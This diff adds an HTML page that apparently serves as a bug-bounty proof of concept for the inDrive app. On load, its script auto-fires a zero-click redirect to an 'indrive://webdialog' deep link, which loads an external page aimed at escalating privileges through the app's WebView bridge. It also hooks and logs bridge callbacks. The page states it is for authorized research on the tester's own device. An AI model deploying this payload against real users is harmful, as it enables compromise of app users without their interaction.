@@ -1,0 +1,15 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>launcher-auto-v4</title></head>
+<body>
+<p>zero-click launcher — elcaucano — HackerOne. Own device, operator-approved.</p>
+<div id="log"></div>
+<script>
+function log(t){ var d=document.createElement("div"); d.style.fontSize="11px"; d.style.borderTop="1px solid #ccc"; d.textContent=t; document.getElementById("log").appendChild(d); }
+// auto-fire on load (zero-click: no user interaction beyond navigation)
+window.callWebView = function(o){ try{ log("CALLBACK: " + JSON.stringify(o)); }catch(e){} };
+window.location.href = "indrive://webdialog?url=" + encodeURIComponent("https://juanestebanmunoz2009-pixel.github.io/indrivepoc/poc_bridge_escalation_v4.html");
+log("redirect fired");
+</script>
+</body>
+</html>
